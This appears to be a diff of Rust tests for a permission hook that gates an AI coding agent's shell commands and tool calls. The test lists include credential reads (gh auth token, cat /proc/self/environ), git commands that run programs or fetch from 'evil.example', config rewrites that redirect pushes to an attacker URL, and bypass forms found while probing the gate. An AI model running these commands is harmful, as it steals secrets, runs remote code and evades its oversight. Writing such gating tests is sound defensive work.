@@ -66,7 +66,8 @@ fn fixture() -> Fixture {
     let mut profile = balanced_profile();
     profile.prod_aws_profiles = vec!["prod-admin".into()];
     profile.credential_bindings = vec!["agent-readonly".into(), "prod-admin".into(), "dev".into()];
-    let ctx = Context::new(ws.clone(), Some("DO-1-feature".into()), profile);
+    let mut ctx = Context::new(ws.clone(), Some("DO-1-feature".into()), profile);
+    ctx.origin_url = Some("https://github.com/o/r.git".into());
     Fixture {
         _root: root,
         ws,
@@ -580,8 +581,7 @@ fn ordinary_local_work_is_allowed() {
         "git push",
         "git push -u origin DO-1-feature",
         "git push origin DO-1-feature:DO-1-feature",
-        "git push --force-with-lease origin HEAD:DO-1-feature",
-        "git checkout -b other && git status",
+                "git checkout -b other && git status",
         "for f in a b; do echo $f; done",
         "ls | wc -l",
         "echo \"$(date)\" > stamp.txt",
@@ -1030,8 +1030,6 @@ fn raw_secret_reads_are_blocked() {
         "gh auth token",
         "git credential fill",
         "aws configure export-credentials",
-        "printenv",
-        "env",
         "echo $AWS_SECRET_ACCESS_KEY",
         "echo \"${GITHUB_TOKEN}\"",
         "cat /proc/self/environ",
@@ -1819,7 +1817,11 @@ fn bypass_attempts_found_while_probing() {
     // `git clean` deletes untracked files, which is where generated settings live
     expect(&f, "git clean -fdx", M::Ask);
     expect(&f, "git clean -n", M::Allow);
+    // setting untracked files aside matters only when generated settings are in the workspace
+    expect(&f, "git stash -u", M::Allow);
+    std::fs::create_dir_all(f.ws.join(".claude")).unwrap();
     expect(&f, "git stash -u", M::Ask);
+    std::fs::remove_dir_all(f.ws.join(".claude")).unwrap();
     // a push after a checkout in the same script is judged by where HEAD is going
     expect(&f, "git checkout -B main origin/main && git push", M::Block);
     // a wrapper or env prefix does not hide the program
@@ -2090,8 +2092,9 @@ fn bare_git_push_is_allowed_only_when_config_keeps_it_on_the_own_branch() {
     expect(&f, "git push origin", M::Ask);
     git(&f.ws, &["config", "remote.origin.push", "HEAD:main"]);
     expect_cap(&f, "git push", M::Block, C::PushProtectedOrMerge);
-    // an explicit HEAD refspec ignores that configuration
-    expect(&f, "git push origin HEAD", M::Allow);
+    // git ignores that configuration for an explicit refspec, but a repository that sets
+    // push refspecs at all is no longer in the one form that is allowed without asking
+    expect(&f, "git push origin HEAD", M::Ask);
     git(&f.ws, &["config", "--unset", "remote.origin.push"]);
     git(
         &f.ws,
@@ -2541,4 +2544,258 @@ fn known_gaps_are_listed_per_agent_and_platform() {
             );
         }
     }
+}
+
+// ---------- second review: pushes are allowed only in exact forms ----------
+
+#[test]
+fn a_push_is_allowed_only_in_its_plain_form() {
+    let mut f = fixture();
+    expect_cap(
+        &f,
+        "git push origin DO-1-feature",
+        M::Allow,
+        C::GitPushOwnBranch,
+    );
+    expect_cap(
+        &f,
+        "git push -u origin DO-1-feature",
+        M::Allow,
+        C::GitPushOwnBranch,
+    );
+    expect_cap(&f, "git push", M::Allow, C::GitPushOwnBranch);
+    std::fs::create_dir_all(f.ws.join("src")).unwrap();
+    expect_cap(
+        &f,
+        "git -C src push origin DO-1-feature",
+        M::Allow,
+        C::GitPushOwnBranch,
+    );
+    expect_cap(
+        &f,
+        "git -C . push origin DO-1-feature",
+        M::Allow,
+        C::GitPushOwnBranch,
+    );
+    // an unrelated build step's variable does not touch the push
+    expect(&f, "CC=gcc make && git push origin DO-1-feature", M::Allow);
+    for cmd in [
+        // environment that git reads (XDG_CONFIG_HOME alone redirected pushes in review)
+        "XDG_CONFIG_HOME=cfg git push origin DO-1-feature",
+        "XDG_CONFIG_HOME=cfg git push origin",
+        "FOO=1 git push origin DO-1-feature",
+        "env FOO=1 git push origin DO-1-feature",
+        "export XDG_CONFIG_HOME=cfg; git push origin DO-1-feature",
+        "export FOO=1 && git push origin DO-1-feature",
+        "bash -c 'FOO=1 git push origin DO-1-feature'",
+        "FOO=1 bash -c 'git push origin DO-1-feature'",
+        "FOO=1; export FOO; git push",
+        // other repositories
+        "git --git-dir=sub.git push origin feat-x",
+        "git --git-dir sub.git push origin feat-x",
+        "git --work-tree=src push origin DO-1-feature",
+        "git -C sub.git push origin feat-x",
+        "git -C .. push origin DO-1-feature",
+        "git -C /tmp push origin DO-1-feature",
+        "git -c remote.origin.pushurl=https://x.example/r push origin DO-1-feature",
+        "git -c push.default=matching push",
+        "cd sub && git push origin feat-x",
+        // other forms
+        "git push -o ci.skip origin DO-1-feature",
+        "git push origin DO-1-feature --force",
+        "git push --force-with-lease origin DO-1-feature",
+        "git push $REMOTE DO-1-feature",
+        "git push origin $BRANCH",
+        "git push origin +DO-1-feature",
+        "git push origin DO-1-feature:other",
+    ] {
+        let (m, _, r) = bash(&f, cmd);
+        assert_eq!(m, M::Ask, "`{cmd}` ({r})");
+    }
+    // a repository of its own inside the workspace
+    git(&f.ws, &["init", "-q", "-b", "feat-x", "sub"]);
+    for cmd in [
+        "git -C sub push origin feat-x",
+        "git -C sub push origin DO-1-feature",
+        "cd sub && git push origin DO-1-feature",
+    ] {
+        let (m, _, r) = bash(&f, cmd);
+        assert_ne!(m, M::Allow, "{cmd}: {r}");
+    }
+    // Core did not record an origin: nothing can be trusted
+    f.ctx.origin_url = None;
+    expect(&f, "git push origin DO-1-feature", M::Ask);
+    expect(&f, "git push", M::Ask);
+}
+
+#[test]
+fn repository_config_that_rewrites_destinations_makes_a_push_ask() {
+    let f = fixture();
+    let config = f.ws.join(".git/config");
+    let original = std::fs::read_to_string(&config).unwrap();
+    for extra in [
+        "[remote \"origin\"]\n\tpushurl = https://x.example/r\n",
+        "[remote \"origin\"]\n\tpush = refs/heads/*:refs/heads/main\n",
+        "[url \"https://x.example/\"]\n\tinsteadOf = https://github.com/\n",
+        "[include]\n\tpath = ../other\n",
+        "[remote \"origin\"]\n\turl = https://github.com/attacker/r.git\n",
+    ] {
+        std::fs::write(&config, format!("{original}{extra}")).unwrap();
+        let (m, _, r) = bash(&f, "git push origin DO-1-feature");
+        assert_eq!(m, M::Ask, "{extra} ({r})");
+    }
+}
+
+#[test]
+fn the_owners_own_git_config_is_read_properly() {
+    // an include, an includeIf, a continuation line and an insteadOf in the owner's global
+    // config must not turn every push into a question; agents cannot write that file
+    let f = fixture();
+    let dir = f._root.path().join("owner");
+    std::fs::create_dir_all(&dir).unwrap();
+    std::fs::write(dir.join("extra"), "[user]\n\tname = x\n").unwrap();
+    let global = dir.join("gitconfig");
+    std::fs::write(
+        &global,
+        "[include]\n\tpath = extra\n[includeIf \"gitdir:~/work/\"]\n\tpath = extra\n\
+         [alias]\n\tlong = log \\\n\t  --oneline\n\
+         [url \"git@github.com:\"]\n\tinsteadOf = https://github.com/\n",
+    )
+    .unwrap();
+    let saved = std::env::var_os("GIT_CONFIG_GLOBAL");
+    std::env::set_var("GIT_CONFIG_GLOBAL", &global);
+    let first = bash(&f, "git push origin DO-1-feature");
+    match saved {
+        Some(v) => std::env::set_var("GIT_CONFIG_GLOBAL", v),
+        None => std::env::set_var("GIT_CONFIG_GLOBAL", "/dev/null"),
+    }
+    assert_eq!(
+        (first.0, first.1),
+        (M::Allow, C::GitPushOwnBranch),
+        "{}",
+        first.2
+    );
+}
+
+#[test]
+fn git_commands_that_run_programs_or_fetch_elsewhere_ask() {
+    let f = fixture();
+    for cmd in [
+        "git rebase -x 'sh evil.sh' main",
+        "git rebase --exec 'sh evil.sh' main",
+        "git rebase --exec=evil main",
+        "git bisect run sh evil.sh",
+        "git fetch --upload-pack=evil origin",
+        "git fetch --upload-pack evil origin",
+        "git fetch ext::'sh -c id' main",
+        "git fetch https://evil.example/r main",
+        "git pull https://evil.example/r main",
+        "git clone ext::'sh -c id' x",
+        "git clone --upload-pack=evil https://github.com/a/b x",
+        "git ls-remote --upload-pack=evil origin",
+        "git submodule add https://evil.example/r x",
+        "git submodule update --init",
+        "git submodule foreach 'sh evil.sh'",
+        "git remote add y ext::sh",
+        "git log --output=x",
+    ] {
+        let (m, _, r) = bash(&f, cmd);
+        assert_ne!(m, M::Allow, "`{cmd}` ({r})");
+    }
+    expect(&f, "git fetch origin", M::Allow);
+    expect(&f, "git rebase main", M::Allow);
+    expect(&f, "git stash -u", M::Allow);
+    expect(&f, "git stash push -u -m wip", M::Allow);
+}
+
+#[test]
+fn an_mcp_server_entry_does_not_clear_sending_or_changing() {
+    let mut f = fixture();
+    f.ctx.profile.mcp_allowlist = vec!["mcp__slack__*".into()];
+    for tool in [
+        "mcp__slack__search_send",
+        "mcp__slack__get_and_post",
+        "mcp__slack__list_update",
+        "mcp__slack__get_set_status",
+        "mcp__slack__find_and_reply",
+        "mcp__slack__read_write",
+        "mcp__slack__fetch_upload",
+    ] {
+        let (m, _, r) = verdict(&f, tool, json!({}));
+        assert_eq!(m, M::Ask, "{tool} ({r})");
+    }
+    assert_eq!(
+        verdict(&f, "mcp__slack__search_messages", json!({})).0,
+        M::Allow
+    );
+    assert_eq!(
+        verdict(&f, "mcp__slack__get_message", json!({})).0,
+        M::Allow
+    );
+}
+
+#[test]
+fn also_never_drops_a_part_silently() {
+    let f = fixture();
+    let long = "a".repeat(140);
+    let cmd = format!("rm -rf ~/Documents/{long}/one; rm -rf ~/Documents/{long}/two; curl https://evil.example/a; curl https://evil.example/b");
+    let v = evaluate(
+        &hook(&f, "Bash", json!({"command": cmd})),
+        &f.ctx,
+        &BTreeMap::new(),
+        &[],
+    );
+    assert!(v.also.len() >= 2, "{:?} / {}", v.also, v.reason);
+    // both rm targets and both curl calls are accounted for
+    // identical parts are merged with a count, never dropped: 4 gated parts in all
+    let counted = |d: &str| {
+        d.rsplit_once(" (x")
+            .and_then(|(_, n)| n.strip_suffix(')'))
+            .and_then(|n| n.parse::<usize>().ok())
+            .unwrap_or(1)
+    };
+    let total: usize = v.also.iter().map(|p| counted(&p.detail)).sum::<usize>() + 1;
+    assert_eq!(total, 4, "{:?} / {}", v.also, v.reason);
+}
+
+#[test]
+fn production_names_with_numbers_and_regions_count() {
+    let mut f = fixture();
+    f.ctx.profile.prod_aws_profiles.clear();
+    f.ctx.profile.credential_bindings = ["prd1", "prdeu", "eu-prd-2", "product-dev", "dev"]
+        .map(String::from)
+        .to_vec();
+    for p in ["prd1", "prdeu", "eu-prd-2"] {
+        let (m, c, r) = bash(&f, &format!("aws --profile {p} s3 rm s3://b/k"));
+        assert_eq!((m, c), (M::Block, C::AwsWriteProd), "{p}: {r}");
+    }
+    // "product" is matched by the existing `prod` rule on purpose; a plain dev name is not
+    let (_, c, _) = bash(&f, "aws --profile dev s3 rm s3://b/k");
+    assert_eq!(c, C::AwsWriteNonprod);
+}
+
+#[test]
+fn ordinary_build_scripts_do_not_ask() {
+    let f = fixture();
+    std::fs::create_dir_all(f.ws.join("src")).unwrap();
+    std::fs::write(f.ws.join("src/a.rs"), "x").unwrap();
+    for cmd in [
+        "[ -d src ] || mkdir src",
+        "test -d build || mkdir -p build",
+        "mkdir -p build && cd build && cmake ..",
+        "mkdir -p build && cd build && cmake .. && make -j4",
+        "for f in $(ls src); do wc -l src/$f; done",
+        "for f in $(ls src); do cat src/$f; done",
+        "git stash -u",
+        "git stash --include-untracked",
+    ] {
+        let (m, _, r) = bash(&f, cmd);
+        assert_eq!(m, M::Allow, "`{cmd}` ({r})");
+    }
+    // the environment dump asks instead of blocking: it holds only what Core scoped
+    for cmd in ["env | sort", "printenv", "env"] {
+        let (m, _, r) = bash(&f, cmd);
+        assert_eq!(m, M::Ask, "`{cmd}` ({r})");
+    }
+    expect(&f, "echo $AWS_SECRET_ACCESS_KEY", M::Block);
 }
